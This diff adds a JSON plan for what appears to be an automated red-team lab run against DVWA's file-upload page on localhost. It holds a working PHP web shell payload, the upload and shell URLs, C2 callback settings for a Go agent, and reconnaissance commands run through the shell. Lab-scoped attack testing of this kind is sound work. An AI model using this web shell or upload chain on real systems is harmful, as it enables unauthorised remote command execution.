@@ -1,0 +1,65 @@
+{
+  "schema": "kara.redteam-plan/v1",
+  "data_nature": "synthetic_lab",
+  "source": "kara-redteam-lab",
+  "reference": "digininja/DVWA file upload low.php",
+  "plan_id": "lab-dvwa-upload-20261224",
+  "targets": [
+    "http://127.0.0.1:18091"
+  ],
+  "c2": {
+    "bind_host": "0.0.0.0",
+    "callback_host": "host.docker.internal",
+    "port": 0,
+    "agent_kind": "go",
+    "agent_path": "/opt/kara-agent"
+  },
+  "initial_access": {
+    "kind": "http-file-upload",
+    "session_id": "www",
+    "session_role": "user",
+    "url": "http://127.0.0.1:18091/vulnerabilities/upload/",
+    "method": "POST",
+    "file_field": "uploaded",
+    "filename": "kara_upload_20261224.php",
+    "file_content": "<?php echo 'KARA_WEBSHELL_OK'; system($_GET['cmd']); ?>",
+    "file_content_type": "application/x-php",
+    "form_extra": {
+      "Upload": "Upload",
+      "MAX_FILE_SIZE": "100000"
+    },
+    "shell_url": "http://127.0.0.1:18091/hackable/uploads/kara_upload_20261224.php",
+    "shell_method": "GET",
+    "command_param": "cmd",
+    "command_location": "query",
+    "remote_path": "/var/www/html/hackable/uploads/kara_upload_20261224.php"
+  },
+  "privilege_escalation": {
+    "kind": "none"
+  },
+  "lateral_movement": {
+    "kind": "none"
+  },
+  "persistence": {
+    "kind": "none"
+  },
+  "collection": [
+    {
+      "name": "id",
+      "session": "www",
+      "command": "id"
+    },
+    {
+      "name": "hostname",
+      "session": "www",
+      "command": "hostname"
+    },
+    {
+      "name": "kernel",
+      "session": "www",
+      "command": "uname -srm"
+    }
+  ],
+  "rollback": true,
+  "plan_sha256": "01c5edf5cfb43a38985443283a451e8589d0636066f493f90dd4c1a175242b10"
+}
